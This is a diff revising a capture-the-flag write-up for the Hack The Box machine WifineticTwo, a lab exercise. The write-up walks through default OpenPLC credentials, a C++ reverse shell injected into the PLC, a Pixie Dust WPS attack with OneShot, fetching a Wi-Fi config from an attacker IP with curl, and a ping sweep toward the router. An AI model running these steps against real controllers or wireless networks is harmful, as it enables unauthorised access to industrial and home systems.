@@ -6,13 +6,15 @@ thumbnail: https://labs.hackthebox.com/storage/avatars/16c5889acc1ca177c6b343c76
 active: false
 ---
 
+WifineticTwo is a Medium Linux box with a wireless twist. An OpenPLC panel with default credentials runs attacker-supplied C++ for the first shell. From there the host can see a WPS-enabled access point, and a Pixie Dust attack recovers its WPA key; connecting to that network puts you on the internal segment with the router as the final target.
+
 # OpenPLC Panel
 
-We can visit the OpenPLC login panel at http://wifinetictwo.htb/login
+Port 80 serves an OpenPLC login panel at http://wifinetictwo.htb/login.
 
-After trying some XSS, turns out the creds are just default (openplc, openplc)
+After poking at it, the credentials turn out to be the defaults: `openplc` / `openplc`.
 
-On the hardware panel we can add our own C++ code to the PLC. I'll overwrite initCustomLayer() and add a simple reverse shell:
+OpenPLC's hardware page compiles custom C++ for the PLC runtime, which runs as root. Overwriting `initCustomLayer()` with a reverse shell is enough:
 
 ```cpp
 #include <iostream>
@@ -29,6 +31,8 @@ Upgrade shell:
 ```sh
 python3 -c 'import pty; pty.spawn("/bin/bash")'
 ```
+
+This host has a `wlan0` interface, which is unusual for a server. Scan for nearby networks:
 
 ```sh
 iw wlan0 scan
@@ -76,13 +80,11 @@ BSS 02:00:00:00:01:00(on wlan0)
 
 # WPS Attack
 
-It's running WPS, read this article: [https://firewalltimes.com/wps-attacks/](https://firewalltimes.com/wps-attacks/)
+The access point has WPS enabled (see the `WPS` block above). This article is good background on the weakness: [https://firewalltimes.com/wps-attacks/](https://firewalltimes.com/wps-attacks/)
 
-Researched into "Pixie Attack", a way to brute force WPS pins.
-Tried Reaver, couldn't get it to run with it's dependencies decided to look for another one.
-Found a repo here: [https://github.com/kimocoder/OneShot](https://github.com/kimocoder/OneShot)
+The technique that fits is the Pixie Dust attack, which recovers the WPS PIN offline. Reaver wouldn't cooperate with its dependencies here, so I used OneShot instead: [https://github.com/kimocoder/OneShot](https://github.com/kimocoder/OneShot)
 
-Move pixiewps and OneShot into a folder, zip and curl onto the victim.
+Bundle `pixiewps` and OneShot together, transfer the archive onto the box, and run it:
 
 ```sh
 python3 oneshot.py -i wlan0 -K
@@ -126,7 +128,7 @@ Select target (press Enter to refresh): 1
 [+]
 ```
 
-Connect to the WiFi: [https://wiki.somlabs.com/index.php/Connecting_to_WiFi_network_using_systemd_and_wpa-supplicant](https://wiki.somlabs.com/index.php/Connecting_to_WiFi_network_using_systemd_and_wpa-supplicant)
+With the PSK recovered, connect to `plcrouter`. This guide covers the systemd and wpa_supplicant setup: [https://wiki.somlabs.com/index.php/Connecting_to_WiFi_network_using_systemd_and_wpa-supplicant](https://wiki.somlabs.com/index.php/Connecting_to_WiFi_network_using_systemd_and_wpa-supplicant)
 
 ```sh
 curl http://10.10.15.64:8000/wifinetictwo/wpa_supplicant.conf >> /etc/wpa_supplicant/wpa_supplicant-wlan0.conf
@@ -136,7 +138,7 @@ systemctl restart systemd-networkd.service
 systemctl restart wpa_supplicant@wlan0.service
 ```
 
-Ping sweep:
+Now on the wireless network, sweep it for live hosts:
 
 ```sh
 for i in {1..254} ;do (ping -c 1 10.0.3.$i | grep "bytes from" &) ;done
@@ -175,3 +177,5 @@ PORT     STATE SERVICE
 8080/tcp open  http-alt
 MAC Address: 00:16:3E:00:00:00 (Unknown)
 ```
+
+The gateway at `10.0.3.1` is the access point itself, and it has SSH open. Pivoting onto it is the path to root.
